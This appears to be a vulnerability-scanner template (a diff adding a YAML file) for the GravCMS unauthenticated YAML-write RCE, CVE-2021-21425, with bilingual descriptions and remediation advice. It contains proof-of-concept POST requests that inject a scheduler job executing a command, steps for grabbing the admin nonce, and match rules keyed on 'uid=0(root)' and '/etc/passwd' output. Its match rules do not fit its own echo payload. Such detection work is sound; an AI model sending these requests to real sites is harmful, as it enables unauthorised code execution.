@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-5070'
+Name: 'GravCMS未经身份验证的任意YAML写入-RCE（CVE-2021-21425）'
+CVEId: 'CVE-2021-21425'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/admin/config/site'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      ...
+      task=SavaDefault&data[title]=PWNED&admin-nonce=xxx
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/admin/config/scheduler'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.150 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Referer: http://192.168.179.131/admin/forgot
+      Cookie: grav-site-1dfbe94-admin=s2pca2cleqg78u8iit6v593h60
+    PostData: |-
+      task=SaveDefault&data%5Bcustom_jobs%5D%5Bmdisec21%5D%5Bcommand%5D=/usr/bin/echo
+      &data%5Bcustom_jobs%5D%5Bmdisec21%5D%5Bargs%5D=1337
+      &data%5Bcustom_jobs%5D%5Bmdisec21%5D%5Bat%5D=*+*+*+*+*
+      &data%5Bcustom_jobs%5D%5Bmdisec21%5D%5Boutput%5D=/tmp/1.txt
+      &data%5Bcustom_jobs%5D%5Bmdisec21%5D%5Boutput_mode%5D=append
+      &admin-nonce=b78bb0a12604579896f9b4796dde8833
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】GravCMS未经身份验证的任意YAML写入-RCE（CVE-2021-21425）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EGravCMS未经身份验证的任意YAML写入-RCE（CVE-2021-21425）%3C/h1%3E
+  %3Cp%3E详情分析可以见：%3Ca href="https://pentest.blog/unexpected-journey-7-gravcms-unauthenticated-arbitrary-yaml-write-update-leads-to-code-execution/"%3Ehttps://pentest.blog/unexpected-journey-7-gravcms-unauthenticated-arbitrary-yaml-write-update-leads-to-code-execution/%3C/a%3E%3C/p%3E
+  %3Cp%3E任意YAML文件写入：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E1 –访问hxxp://target/admin URL.。%3C/li%3E
+  %3Cli%3E2 –获取cookie并从登录表单中提取admin-nonce值。%3C/li%3E
+  %3Cli%3E3-执行以下POST请求。%3C/li%3E
+  %3C/ul%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /admin/config/site HTTP/1.1
+  HOST: target
+  ...
+  task=SavaDefault&data[title]=PWNED&admin-nonce=xxx
+  %3C/pre%3E
+  %3Cp%3Erce：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /admin/config/scheduler HTTP/1.1
+  Host: 192.168.179.131
+  Content-Length: 348
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  Origin: http://192.168.179.131
+  Content-Type: application/x-www-form-urlencoded
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.150 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6794）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106794
+  https://nvd.nist.gov/vuln/detail/CVE-2021-21425
+  https://nvd.nist.gov/vuln/detail/CVE-2021-21425%3C/a%3E%3C/li%3E
+  https://github.com/getgrav/grav-plugin-admin/security/advisories/GHSA-6f53-6qgv-39pj
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: GravCMS未经身份验证的任意YAML写入-RCE（CVE-2021-21425）
+    Description: |
+      【语料描述】GravCMS未经身份验证的任意YAML写入-RCE（CVE-2021-21425）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EGravCMS未经身份验证的任意YAML写入-RCE（CVE-2021-21425）%3C/h1%3E
+      %3Cp%3E详情分析可以见：%3Ca href="https://pentest.blog/unexpected-journey-7-gravcms-unauthenticated-arbitrary-yaml-write-update-leads-to-code-execution/"%3Ehttps://pentest.blog/unexpected-journey-7-gravcms-unauthenticated-arbitrary-yaml-write-update-leads-to-code-execution/%3C/a%3E%3C/p%3E
+      %3Cp%3E任意YAML文件写入：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E1 –访问hxxp://target/admin URL.。%3C/li%3E
+      %3Cli%3E2 –获取cookie并从登录表单中提取admin-nonce值。%3C/li%3E
+      %3Cli%3E3-执行以下POST请求。%3C/li%3E
+      %3C/ul%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /admin/config/site HTTP/1.1
+      HOST: target
+      ...
+      task=SavaDefault&data[title]=PWNED&admin-nonce=xxx
+      %3C/pre%3E
+      %3Cp%3Erce：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /admin/config/scheduler HTTP/1.1
+      Host: 192.168.179.131
+      Content-Length: 348
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      Origin: http://192.168.179.131
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.150 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6794）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6794)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6794). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
